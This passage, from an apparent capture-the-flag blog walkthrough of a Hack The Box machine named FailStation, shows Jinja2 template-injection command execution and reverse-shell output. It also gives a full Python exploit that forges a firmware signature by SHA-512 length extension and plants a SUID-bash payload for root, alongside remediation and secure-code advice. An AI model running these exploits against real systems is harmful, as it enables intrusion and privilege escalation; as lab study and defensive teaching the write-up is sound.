+# ... same update query, then: curl -s http://127.0.0.1:9000/api/v1/top &gt;/dev/null  (to trigger it)
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">1 '{{7*7}}' → '#1 49 — 999999 pts'
+</code></pre>
+<p>The expression evaluated to <code>49</code> instead of being shown as literal text — confirmed server-side template injection, powered by Jinja2's <code>cycler</code> builtin.</p>
+<pre><code class="language-text">#1 uid=987(fs-leaderboard) gid=986(fs-leaderboard) groups=986(fs-leaderboard),987(fs-svcs) — 999999 pts
+</code></pre>
+<p><code>os.popen('id')</code> ran under the <code>fs-leaderboard</code> account, not <code>www-data</code> — a different, more interesting user to be.</p>
+<pre><code class="language-text">connect to [10.10.15.134] from (UNKNOWN) [10.129.69.113] 56142
+fs-leaderboard@failstation:/opt/fs-leaderboard$ whoami
+fs-leaderboard
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong> The <code>fs-leaderboard</code> service renders <code>display_name</code> by passing it through Jinja2 instead of simple string formatting, so any value we can write into that column becomes executable template code the moment someone (or the API itself) requests the leaderboard. Because <code>cycler</code> is a Jinja2 builtin that exposes a path to Python's global namespace, we can reach <code>os.popen</code> directly without needing Flask's <code>config</code>/<code>self.__init__</code> tricks. That gives us command execution as <code>fs-leaderboard</code>, a separate account from <code>www-data</code> — a genuine lateral move, not just the same shell again.</p>
+<h4>Step 6 — Privilege Escalation to Root</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find a path from <code>fs-leaderboard</code> to root.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Stabilize the shell again</p>
+</blockquote>
+<pre><code class="language-bash">fs-leaderboard@failstation:~$ python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+# Ctrl+Z, then: stty raw -echo; fg, then press Enter twice
+fs-leaderboard@failstation:~$ export TERM=xterm-256color
+</code></pre>
+<blockquote>
+<p>Investigate the groups this account belongs to</p>
+</blockquote>
+<pre><code class="language-bash">fs-leaderboard@failstation:~$ cat /etc/group | grep -E '986|987'
+fs-leaderboard@failstation:~$ find / -group fs-svcs -type d -writable 2&gt;/dev/null
+fs-leaderboard@failstation:~$ ls -la /var/lib/failstation/updates/incoming/
+fs-leaderboard@failstation:~$ ps aux | grep -E 'incron|fw-verify|failstation'
+fs-leaderboard@failstation:~$ cat /etc/incron.d/fw-verification 2&gt;/dev/null
+fs-leaderboard@failstation:~$ cat /usr/local/sbin/fw-verify
+</code></pre>
+<p>This account is a member of <code>fs-svcs</code>, a group that owns write access to a directory being watched by <code>incrond</code> (root's filesystem-event cron), which runs <code>/usr/local/sbin/fw-verify</code> whenever a new file appears there. That script verifies and installs signed &quot;firmware&quot; update bundles — as root.</p>
+<p>Reading <code>fw-verify</code> line by line turns up the real bug: the manifest's signature is computed as <code>hashlib.sha512(key + manifest).hexdigest()</code> and compared with <code>hmac.compare_digest</code>. Using <code>hmac.compare_digest</code> for the comparison is good practice (it avoids timing attacks), but the signature itself is not an HMAC — it is a plain SHA-512 hash of <code>key</code> concatenated with the data. That construction is vulnerable to a length-extension attack: given one valid <code>(manifest, signature)</code> pair, anyone can compute a valid signature for <code>manifest + padding + extra_data</code>, without ever knowing <code>key</code>. (The firmware's own signature, by contrast, <em>is</em> computed with real <code>hmac.new(key, fw_data, hashlib.sha512)</code> — that one is safe, so the attack has to go through the manifest instead.) The verifier also parses the manifest by searching for the <em>last</em> <code>{</code> character in the file (<code>jget</code>), so appended JSON silently overrides the original fields.</p>
+<p>A second detail from the source matters for later: <code>fw-verify</code> reads a <code>post_install</code> field from the manifest and runs it with <code>os.path.join(extraction_dir, post_install)</code> — which only works if <code>post_install</code> is a relative path.</p>
+<blockquote>
+<p>Forge a signed update using a SHA-512 length-extension attack</p>
+</blockquote>
+<pre><code class="language-python"># root_exploit.py
+import tarfile, json, os, shutil, io, sys
+
+SRC = &quot;/opt/failstation/firmware/firmware-14.10.fsup&quot;   # a legitimately signed bundle found on the box
+INCOMING = &quot;/var/lib/failstation/updates/incoming&quot;
+OUT = &quot;/tmp/pwn.fsup&quot;
+KEY_LEN = int(sys.argv[1]) if len(sys.argv) &gt; 1 else 16   # hinted by a source comment: &quot;os.urandom(16)&quot;
+
+# SHA-512 length-extension implementation
+K = [ ... ]   # standard SHA-512 round constants
+MASK = (1 &lt;&lt; 64) - 1
+def rotr(x, n): return ((x &gt;&gt; n) | (x &lt;&lt; (64 - n))) &amp; MASK
+
+def compress(state, block):
+    # standard SHA-512 compression function, one 128-byte block at a time
+    ...
+
+def sha_pad(msg_len):
+    zero = (112 - (msg_len + 1) % 128) % 128
+    return b'\x80' + b'\x00' * zero + (msg_len * 8).to_bytes(16, 'big')
+
+def extend(sig_hex, orig_len, append):
+    # treat the known signature as the hash's internal state and keep hashing from there
+    state = [int(sig_hex[i*16:(i+1)*16], 16) for i in range(8)]
+    glue = sha_pad(orig_len)
+    total_before_final = orig_len + len(glue) + len(append)
+    data = append + sha_pad(total_before_final)
+    for i in range(0, len(data), 128):
+        state = compress(state, data[i:i+128])
+    return ''.join(f'{x:016x}' for x in state)
+
+# read a known-good bundle as our starting point
+with tarfile.open(SRC, 'r:*') as t:
+    M = t.extractfile('manifest.json').read().strip()
+    sig = t.extractfile('manifest.signature').read().decode().strip()
+    fw = t.extractfile('firmware').read()
+    fw_sig = t.extractfile('firmware.signature').read().decode().strip()
+
+orig_len = KEY_LEN + len(M)
+
+# the JSON we want fw-verify to actually see (jget reads the LAST '{' in the file)
+X = json.dumps({
+    &quot;name&quot;: &quot;pwn&quot;, &quot;version&quot;: &quot;14.11&quot;, &quot;fw_verification&quot;: &quot;x&quot;,
+    &quot;post_install&quot;: &quot;pwn.sh&quot;   # must be a relative path — see fw-verify's os.path.join behavior
+}, separators=(',', ':')).encode()
+
+new_manifest = M + sha_pad(orig_len) + X
+new_sig = extend(sig, orig_len, X)   # valid signature for the extended manifest, no key needed
+
+payload = b&quot;#!/bin/sh\nchmod +s /bin/bash\ncp /root/root.txt /tmp/root.txt\nchmod 644 /tmp/root.txt\n&quot;
+
+def add(t, name, data, mode=0o644):
+    ti = tarfile.TarInfo(name); ti.size = len(data); ti.mode = mode
+    t.addfile(ti, io.BytesIO(data))
+
+with tarfile.open(OUT, 'w') as t:
+    add(t, 'manifest.json', new_manifest)
+    add(t, 'manifest.signature', new_sig.encode())
+    add(t, 'firmware', fw)                          # unchanged — its signature is real HMAC, don't touch it
+    add(t, 'firmware.signature', fw_sig.encode())
+    add(t, 'pwn.sh', payload, mode=0o755)            # packaged inside the bundle, relative path
+
+shutil.copyfile(OUT, os.path.join(INCOMING, 'pwn.fsup'))
+</code></pre>
+<pre><code class="language-bash">fs-leaderboard@failstation:/tmp$ python3 root_exploit.py 16
+fs-leaderboard@failstation:/tmp$ sleep 2
+fs-leaderboard@failstation:/tmp$ /bin/bash -p
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">-rwsr-sr-x 1 root root 1298416 Jul 12 12:58 /bin/bash
+
+bash-5.2# whoami
+root
+bash-5.2# cat /root/root.txt
+&lt;REDACTED&gt;
+</code></pre>
+<pre><code class="language-text">fs-leaderboard@failstation:~$ cat user.txt
+&lt;REDACTED&gt;
+fs-leaderboard@failstation:~$ id
+uid=987(fs-leaderboard) gid=986(fs-leaderboard) groups=986(fs-leaderboard),987(fs-svcs)
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong> <code>fs-leaderboard</code> belongs to <code>fs-svcs</code>, a group with write access to the directory <code>incrond</code> watches on root's behalf. The firmware verifier signs manifests with <code>sha512(key + manifest)</code> instead of HMAC, which is exactly the construction a length-extension attack breaks: starting from one valid signed bundle, we can append our own JSON (overriding <code>post_install</code> to point at a script we control) and compute a matching signature without ever learning the key. We leave the firmware payload and its signature untouched, since that one really is HMAC-protected and would fail if tampered with. Dropping the forged bundle into the watched directory makes <code>incrond</code> run <code>fw-verify</code> as root; it accepts our forged signature, extracts our script, and runs it with root privileges — flipping the SUID bit on <code>/bin/bash</code>, which hands us a root shell on demand.</p>
+<h3>Exploit / Solver Script (full chain summary)</h3>
+<pre><code class="language-text">1. Reverse failstation-client to recover the hidden fsn vhost and the FSSV save format.
+2. Forge an FSSV v2 save with a Lua payload (os.execute) -&gt; reverse shell as www-data.
+3. Read the fsn process's environment for the MySQL credential; enumerate the leaderboard table.
+4. Inject a Jinja2 SSTI payload into leaderboard.display_name, trigger it via /api/v1/top -&gt; shell as fs-leaderboard.
+5. SHA-512 length-extension attack on the firmware manifest's signature to inject a malicious post_install field.
+6. Drop the forged bundle in the incron-watched directory -&gt; fw-verify runs as root -&gt; SUID bash -&gt; root.
+</code></pre>
+<h2>5. Failed Attempts &amp; Lessons Learned</h2>
+<table>
+<thead>
+<tr>
+<th>Attempt</th>
+<th>Why it failed</th>
+<th>Lesson</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Sending only the type-5 (Lua) FSSV chunk, with no slug chunk</td>
+<td>The parser checks the save's game ownership against a slug carried in a separate type-1 chunk, which was missing — server replied &quot;different game&quot;</td>
+<td>Confirm the full chunk structure from disassembly before assuming only the &quot;interesting&quot; chunk matters</td>
+</tr>
+<tr>
+<td>Padding the Lua chunk to an arbitrary length (e.g. 601,389 bytes)</td>
+<td>The 4-byte length prefix itself gets fed into the UTF-8 validator, and the oversized body also tripped nginx's request-size limit (413)</td>
+<td>The chunk length has to satisfy two constraints at once: its little-endian bytes must be valid UTF-8, and the body must stay under nginx's limit</td>
+</tr>
+<tr>
+<td>Setting <code>post_install</code> to an absolute path (<code>/tmp/pwn.sh</code>) in the forged manifest</td>
+<td><code>fw-verify</code> builds the execution path with <code>os.path.join(extraction_dir, post_install)</code>; Python's <code>os.path.join</code> discards the first argument whenever the second one is absolute, so it looked for a file that was never shipped</td>
+<td>Always use a relative path, and package the payload inside the signed bundle itself</td>
+</tr>
+</tbody>
+</table>
+<h2>6. Root Cause</h2>
+<p>Three separate trust failures chain together into full compromise:</p>
+<ol>
+<li>The save-import endpoint executes a chunk of the uploaded file as Lua code with unrestricted access to <code>os.execute</code>, instead of treating the save as inert data. That is insecure deserialization with a built-in code-execution primitive.</li>
+<li>The leaderboard service renders the <code>display_name</code> column through Jinja2 instead of plain string formatting, so any value that reaches that column — including one written through a leaked database credential — can be a live SSTI payload.</li>
+<li>The firmware updater authenticates manifests with <code>sha512(key + manifest)</code> rather than HMAC. That construction is provably breakable: anyone holding one valid signed file can extend it with attacker-controlled fields and compute a matching signature without ever learning the key.</li>
+</ol>
+<p>No single bug here is catastrophic by itself, but each one hands the attacker exactly what they need to clear the next: code execution gets database access, database access gets a template injection, and the template injection reaches a service account positioned to forge root-level firmware updates.</p>
+<h2>7. How to Prevent It (Defense Perspective)</h2>
+<h3>Remediation Recommendations</h3>
+<table>
+<thead>
+<tr>
+<th>Priority</th>
+<th>Fix</th>
+<th>Type</th>
+<th>Effort</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Immediate</td>
+<td>Run save &quot;logic&quot; in a restricted Lua sandbox with no <code>os</code>/<code>io</code> access, or drop server-side Lua execution for saves entirely</td>
+<td>Fix</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>Immediate</td>
+<td>Never render a stored string through a template engine; use plain string formatting for <code>display_name</code> and anything else from the database</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>Immediate</td>
+<td>Replace the manifest's <code>sha512(key + manifest)</code> signature with real HMAC — exactly like the firmware signature already does</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>Short-term</td>
+<td>Reject manifests containing more than one JSON object instead of parsing the last <code>{</code> found in the file</td>
+<td>Hardening</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>Short-term</td>
+<td>Run <code>fw-verify</code> with reduced privileges, and restrict which groups can write into incron-watched directories</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>Long-term</td>
+<td>Move database credentials out of plaintext process environment variables and into a secrets manager</td>
+<td>Architecture</td>
+<td>Medium</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Secure code examples:</strong></p>
+<pre><code class="language-python"># Vulnerable: secret-prefix hash, breakable with a length-extension attack
+want = hashlib.sha512(key + manifest).hexdigest()
+
+# Fixed: real HMAC construction
+want = hmac.new(key, manifest, hashlib.sha512).hexdigest()
+</code></pre>
+<pre><code class="language-python"># Vulnerable: display_name rendered through a template engine
+rendered = jinja2.Template(f&quot;#{rank} {display_name} — {score} pts&quot;).render()
+
+# Fixed: display_name treated as data, never as template code
+rendered = f&quot;#{rank} {display_name} — {score} pts&quot;
+</code></pre>
+<h2>8. Key Takeaways</h2>
+<ul>
+<li>A &quot;static&quot; website that ships a downloadable client is worth reverse-engineering — hidden virtual hosts, APIs, and custom protocols are often only visible from inside the binary.</li>
+<li>A deserializer that evaluates embedded Lua, templates, or other logic with OS access is a code-execution primitive, not a parsing detail.</li>
+<li>Any string column in a database is effectively attacker-controlled the moment there is any path to write it — never feed that kind of value into a template renderer.</li>
+<li><code>hash(secret + data)</code> is not a signature scheme. Only <code>hmac.new()</code> (or an equivalent MAC construction) resists length-extension attacks.</li>
+<li>A root-owned cron or incron job watching a directory that a lower-privileged group can write to is a privilege escalation path, not a convenience feature.</li>
+</ul>
+<h2>9. Short Timeline</h2>
+<p><em>Note: exact timestamps were not captured for every step during testing; the stages below reflect the logical order of operations rather than wall-clock time.</em></p>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Activity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Recon</td>
+<td>Nmap confirms only SSH and HTTP are open</td>
+</tr>
+<tr>
+<td>Web enumeration</td>
+<td>feroxbuster and manual browsing surface <code>/downloads/failstation-client</code> and a hidden <code>/api/</code> backend</td>
+</tr>
+<tr>
+<td>Binary analysis</td>
+<td>Reversing the client reveals the <code>fsn</code> vhost and the FSSV save format</td>
+</tr>
+<tr>
+<td>Foothold</td>
+<td>A forged FSSV save with a Lua payload gives a shell as <code>www-data</code></td>
+</tr>
+<tr>
+<td>Credential discovery</td>
+<td>MySQL credentials recovered from the <code>fsn</code> process environment</td>
+</tr>
+<tr>
+<td>Lateral movement</td>
+<td>Jinja2 SSTI via <code>leaderboard.display_name</code> gives a shell as <code>fs-leaderboard</code></td>
+</tr>
+<tr>
+<td>Privilege escalation</td>
+<td>SHA-512 length-extension attack forges a signed firmware update</td>
+</tr>
+<tr>
+<td>Root</td>
+<td>incron runs <code>fw-verify</code> as root, which sets the SUID bit on <code>/bin/bash</code></td>
+</tr>
+</tbody>
+</table>
+<h2>References</h2>
+<ol>
+<li>OWASP. <em>Server-Side Template Injection</em>. https://owasp.org/www-community/Server_Side_Template_Injection</li>
+<li>PortSwigger. <em>Server-side template injection</em>. https://portswigger.net/web-security/server-side-template-injection</li>
+<li>Wikipedia. <em>Length extension attack</em>. https://en.wikipedia.org/wiki/Length_extension_attack</li>
+<li>MITRE. <em>CWE-502: Deserialization of Untrusted Data</em>. https://cwe.mitre.org/data/definitions/502.html</li>
+<li><code>incron(5)</code> / <code>incrontab(5)</code> manual pages — filesystem-event-based cron daemon documentation.</li>
+</ol>
+
+        </article>
+    </main>
+
+    <!-- SIDEBAR KANAN UNTUK STRIP TOC -->
+    <aside class="toc-sidebar" aria-label="Table of Contents">
+        <div class="toc-wrapper">
+            <nav id="toc-nav" class="toc-nav">
+                <!-- JavaScript akan otomatis men-generate strip berdasarkan tag H2 -->
+            </nav>
+        </div>
+    </aside>
+</div>
+
+<section class="share-section" aria-labelledby="share-title">
+    <h2 id="share-title"><i class="fas fa-share-alt" aria-hidden="true"></i> Share This Write-up</h2>
+    <p>Found an interesting vulnerability or want to discuss it? Share this article with other security professionals:</p>
+    <div class="share-buttons">
+        <a href="https://twitter.com/intent/tweet?text=HTB%20Machine%3A%20FailStation%20%E2%80%94%20Full%20Walkthrough&url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Ffailstation_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn twitter"><i class="fab fa-x-twitter" aria-hidden="true"></i> X (Twitter)<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://www.linkedin.com/sharing/share-offsite/?url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Ffailstation_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn linkedin"><i class="fab fa-linkedin-in" aria-hidden="true"></i> LinkedIn<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://api.whatsapp.com/send?text=HTB%20Machine%3A%20FailStation%20%E2%80%94%20Full%20Walkthrough%20-%20https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Ffailstation_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn whatsapp"><i class="fab fa-whatsapp" aria-hidden="true"></i> WhatsApp<span class="sr-only"> (opens in new tab)</span></a>
+        <button type="button" class="btn share-btn copy" data-copy>
+            <i class="fas fa-link" aria-hidden="true"></i> <span class="copy-label" data-done="Copied!" aria-live="polite">Copy Link</span>
+        </button>
+    </div>
+</section>
+
+
+<aside class="related-section" aria-labelledby="related-title">
+    <h2 id="related-title"><i class="fas fa-link" aria-hidden="true"></i> Related Content</h2>
+    <div class="card-grid">
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/darkness_writeup/">HTB Machine: Darkness — Full Walkthrough</a></h3>
+        </article>
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/spindle_writeup/">HTB Machine: Spindle — Full Walkthrough</a></h3>
+        </article>
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/stream_writeup/">HTB Season 12: Stream — Full Walkthrough</a></h3>
+        </article>
+        
+    </div>
+</aside>
+
+
+            </div>
+        </main>
+
+        <footer class="main-footer">
+            <p class="disclaimer"><strong class="warn">Disclaimer:</strong> All information, techniques, and Proof of Concept (PoC) on this website are intended solely for educational and security research purposes. The author is not responsible for any misuse of this information.</p>
+            <p class="copyright">&copy; 2026 Reylucha Biel / Cybersecurity Journey. All rights reserved.</p>
+        </footer>
+    </div>
+</body>
+</html>
